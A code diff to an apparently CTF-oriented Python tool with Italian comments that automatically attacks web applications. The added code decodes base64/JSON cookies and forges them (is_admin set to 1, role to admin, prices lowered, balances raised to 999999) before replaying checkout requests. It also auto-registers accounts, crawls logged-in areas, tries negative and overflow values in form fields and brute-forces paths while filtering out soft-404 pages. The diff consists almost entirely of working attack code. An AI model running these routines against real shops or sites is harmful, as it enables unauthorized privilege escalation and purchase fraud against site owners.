@@ -232,8 +232,8 @@ def elevate(value):
     booleani ribaltati, ruoli -> admin, numeri -> massimo, varianti in base64."""
     v = value or ""
     out = list(_forge_variants(v))                 # false->true, user->admin, +base64
-    if re.fullmatch(r'\d+', v):                     # contatori/prezzi/punteggi
-        out += ["0", "-1", "99999999", "2147483647", str(int(v) + 1)]  # anche gratis/negativo
+    if re.fullmatch(r'\d+', v):                     # contatori/prezzi/punteggi/indici
+        out += ["0", "-1", "-2", "-3", "99999999", "2147483647", str(int(v) + 1)]
     if len(v) <= 6:                                 # vuoto/corto: valori tipici vincenti
         out += ["admin", "true", "1", "99999999"]
     return list(dict.fromkeys(x for x in out if x != v))
@@ -395,7 +395,8 @@ def _harvest_authed(start, body, action, grab, got):
     host = urllib.parse.urlsplit(start).netloc
     links = list(dict.fromkeys(re.findall(r'(?:href|src)=["\']?([^"\'>\s]+)', body or "")))
     common = ["", "index.php", "home.php", "profile.php", "dashboard.php",
-              "admin.php", "flag.php", "flag", "secret.php", "user.php", "account.php"]
+              "admin.php", "flag.php", "flag", "secret.php", "user.php", "account.php",
+              "cart.php", "buy_list.php", "checkout.php", "sell.php", "orders.php"]
     for href in links[:8] + common:
         u = urllib.parse.urljoin(start if href in common else action, href)
         if urllib.parse.urlsplit(u).netloc != host or _SKIP_EXT.search(u):
@@ -486,6 +487,78 @@ def attack_jwt(start, got):
     return got
 
 
+_ADMIN_KEYS = ("is_admin", "isadmin", "admin", "is_staff", "superuser")
+_ROLE_KEYS = ("role", "ruolo", "type", "tipo", "group", "gruppo", "level", "perm")
+_PRICE_KEYS = ("price", "prezzo", "cost", "costo", "amount", "importo", "total", "totale",
+               "sconto", "discount")                      # da abbassare (1, non 0: spesso >0)
+_RICH_KEYS = ("saldo", "balance", "credit", "credito", "money", "wallet",
+              "punti", "points", "coin", "gold")           # da alzare
+
+
+def _tamper_json(o):
+    """Modifica un oggetto JSON verso privilegi/prezzi vantaggiosi: admin->1,
+    ruolo->admin, prezzi/saldi->0, booleani->true. Usato sui cookie base64/JSON."""
+    if isinstance(o, dict):
+        for k, v in list(o.items()):
+            kl = str(k).lower()
+            if any(s in kl for s in _ADMIN_KEYS):
+                o[k] = 1
+            elif any(kl == s or s in kl for s in _ROLE_KEYS):
+                o[k] = "admin"
+            elif any(s in kl for s in ("qty", "quant")):
+                o[k] = 1
+            elif any(s in kl for s in _PRICE_KEYS):
+                o[k] = 1
+            elif any(s in kl for s in _RICH_KEYS):
+                o[k] = 999999
+            elif isinstance(v, (dict, list)):
+                _tamper_json(v)
+            elif isinstance(v, bool):
+                o[k] = True
+            elif v in (0, "0", "false", "no"):
+                o[k] = 1
+    elif isinstance(o, list):
+        for x in o:
+            _tamper_json(x)
+    return o
+
+
+def attack_json_cookie(start, got):
+    """Cookie = base64 di un JSON (sessione/carrello): decodifica, manomette i
+    valori (is_admin->1, price->0, ...) e rimanda. Pattern comune (Useless login,
+    carrello dei meme shop, ...)."""
+    grab = _grab(got)
+    for c in list(_cj):
+        v = c.value or ""
+        if v.startswith("eyJ") and v.count(".") >= 2:
+            continue  # quello e' un JWT -> lo gestisce attack_jwt
+        try:
+            obj = json.loads(b64d(v))
+        except Exception:
+            continue
+        if not isinstance(obj, (dict, list)):
+            continue
+        payload = json.dumps(_tamper_json(obj), separators=(",", ":")).encode()
+        orig = c.value
+        # muto il valore NEL JAR: cosi' parte col cookie manomesso + gli altri (sessione)
+        for enc in (base64.b64encode, base64.urlsafe_b64encode):
+            c.value = enc(payload).decode().rstrip("=")
+            # prima il checkout (POST), poi le pagine dove compare l'esito/la flag
+            for path, post in (("", 0), ("checkout.php", 1), ("buy_list.php", 0),
+                               ("orders.php", 0), ("purchases.php", 0), ("account.php", 0),
+                               ("home", 0), ("profile.php", 0), ("index.php", 0),
+                               ("flag.php", 0), ("cart.php", 0)):
+                u = urllib.parse.urljoin(start, path)
+                _, hh, bb, _ = http(u, data=({} if post else None),
+                                    note=f"cookie-json {c.name} -> {path or '/'}")
+                _scan_resp(grab, bb, hh, f"cookie-json {c.name}")
+                if got:
+                    c.value = orig
+                    return got
+        c.value = orig
+    return got
+
+
 def _fill_login(form, user, pw):
     """Riempie un form: campi testo -> user, campi password -> pw, il resto
     (hidden, submit/button) resta al suo valore cosi' viene inviato."""
@@ -496,25 +569,68 @@ def _fill_login(form, user, pw):
     return d
 
 
+AUTHED = {}  # inventario dell'area riservata, se il login e' riuscito (per la guida)
+_AUTH_MARKERS = ("logout", "bilancio", "saldo", "carrello", "dashboard", "profil",
+                 "benvenut", "welcome", "shop", "esci", "account")
+
+
+def _authed(bb):
+    return bb and not _is_fail(bb) and any(k in bb.lower() for k in _AUTH_MARKERS)
+
+
+def _explore_authed(start, got):
+    """Da loggato: ri-crawla l'area riservata, popola lo stato (es. il carrello)
+    inviando i form, poi attacca (cookie JSON, elevazione, injection)."""
+    print("  [+] accesso riuscito: esploro e attacco l'area riservata")
+    ainv = inventory(crawl(start)[0])            # ora vede shop/carrello/profilo/...
+    AUTHED.clear(); AUTHED.update(ainv)          # la guida usera' questi form
+    attack_json_cookie(start, got)               # cookie gia' presenti (sessione: is_admin->1)
+    # un form per volta: popola (es. aggiunge 1 item al carrello) e subito tampera il
+    # cookie (prezzo->1) e fa checkout, prima che il carrello si riempia troppo.
+    for ff in ainv["forms"]:
+        if got:
+            break
+        _submit(ff, {n: val for n, _, val in ff["fields"]}, "popola stato")
+        attack_json_cookie(start, got)
+    if not got:
+        attack_elevate(start, ainv, got)         # tampera item_id/prezzi/ruoli nei form
+    if not got:
+        attack_inject(ainv, got)
+    return got
+
+
 def attack_login_flow(start, inv, got):
-    """Tipologia utente+password: se c'e' una registrazione la fa, poi fa login e
-    scansiona la pagina di arrivo e i suoi link (la flag spesso e' nel profilo)."""
+    """Tipologia utente+password: se c'e' una registrazione la fa (spesso fa gia'
+    auto-login), altrimenti fa login; appena entra RI-CRAWLA e RIATTACCA l'area
+    riservata (shop/profilo): i form che contano compaiono solo da loggato."""
     grab = _grab(got)
-    logins = [f for f in inv["forms"] if any(ty == "password" for _, ty, _ in f["fields"])]
+    pw_forms = [f for f in inv["forms"] if any(ty == "password" for _, ty, _ in f["fields"])]
+    # un login vero ha UNA sola password (la registrazione ne ha 2: password+conferma)
+    logins = [f for f in pw_forms
+              if sum(ty == "password" for _, ty, _ in f["fields"]) == 1] or pw_forms
     if not logins:
         return got
     cred = "cysec" + format(int(time.time() * 1000) & 0xffffff, "06x")
-    for f in inv["forms"]:                       # registra, se e' un form di signup
+    for f in inv["forms"]:                        # registra, se e' un form di signup
         npw = sum(1 for _, ty, _ in f["fields"] if ty == "password")
         txt = (f["action"] + " " + " ".join(n + v for n, ty, v in f["fields"]
                if ty in ("submit", "button"))).lower()
         if npw >= 2 or "regist" in txt or "signup" in txt or "sign up" in txt:
-            _submit(f, _fill_login(f, cred, cred), "register")
+            _, hh, bb, _ = _submit(f, _fill_login(f, cred, cred), "register")
+            _scan_resp(grab, bb, hh, "register")
+            if got:
+                return got
+            if _authed(bb):                       # auto-login: esploro subito (niente doppio auth)
+                return _explore_authed(start, got)
             break
-    for f in logins:                             # login + raccolta aree riservate
+    for f in logins:                              # login esplicito
         _, hh, bb, _ = _submit(f, _fill_login(f, cred, cred), "login")
         _scan_resp(grab, bb, hh, "login")
-        if got or _harvest_authed(start, bb, f["action"], grab, got):
+        if got:
+            return got
+        if _authed(bb) and _explore_authed(start, got):
+            return got
+        if _harvest_authed(start, bb, f["action"], grab, got):
             return got
     return got
 
@@ -551,6 +667,13 @@ def discover_paths(start, pages, got):
     sp = urllib.parse.urlsplit(start)
     origin = f"{sp.scheme}://{sp.netloc}/"
     seen = {p["url"].rstrip("/") for p in pages}
+    # baseline soft-404: molti siti rispondono 200 anche ai path inesistenti.
+    # Due baseline (.php e senza estensione): stesso handler -> stessa pagina "vuota"
+    soft = set()
+    for ext in (".php", ""):
+        _, _, b404, _ = http(urllib.parse.urljoin(origin, "zzqNope%d%s" % (int(time.time()) % 9999, ext)),
+                             note="baseline soft-404", timeout=6)
+        soft.add(len(b404 or ""))
     cand = ["flag.txt", ".git/HEAD", "sitemap.xml", "backup.zip", "index.php.bak",
             "robots.txt", ".htaccess", "config.php.bak"]        # alto valore, sempre provati
     for w in _COMMON_PATHS:
@@ -566,7 +689,8 @@ def discover_paths(start, pages, got):
         if len(tried) > 80:
             break
         s, hh, bb, _ = http(u, note=f"path {c}", timeout=6)
-        if s and s not in (404, None, 403):
+        if (s and s not in (404, None, 403)
+                and all(abs(len(bb or "") - sl) > 24 for sl in soft)):  # salta i soft-404
             print(f"  [{s}] {u}")
             if c == ".git/HEAD" and "ref:" in bb:
                 print("      [!] repo .git esposto: scaricalo per il sorgente "
@@ -581,6 +705,8 @@ def _auto_solve(start, inv, pages, got):
     """Lancia gli attacchi per tecnica sull'inventario, si ferma alla prima flag."""
     print("-- Attacchi automatici (per tecnica, su tutti gli input) --")
     for name, fn in (("access control / elevazione", lambda: attack_elevate(start, inv, got)),
+                     ("cookie base64/JSON (is_admin, prezzi)",
+                      lambda: attack_json_cookie(start, got)),
                      ("SQL injection (login user+pass incluso)",
                       lambda: attack_sqli(start, inv, got)),
                      ("login utente+password (anche registrazione)",
@@ -1328,6 +1454,7 @@ def t_auto(url=None):
         url = "http://" + url
     _cj.clear()
     SEEN.clear()
+    AUTHED.clear()
     print(f"\n=== {url}  (discovery...)")
     pages, flags, frags = crawl(url)
     if not pages:
@@ -1356,8 +1483,8 @@ def t_auto(url=None):
         for c in cand[:10]:
             print(f"       {c}")
 
-    # non risolta: menu delle alternative; scegli un numero per i passi dettagliati
-    alts = _alternatives(url, inv, frags)
+    # non risolta: menu delle alternative (se siamo entrati, usa i form dell'area riservata)
+    alts = _alternatives(url, AUTHED or inv, frags)
     print("\n== Alternative — scrivi il NUMERO per i passi dettagliati ==")
     for i, a in enumerate(alts, 1):
         print(f"  {i}) {a['t']}")
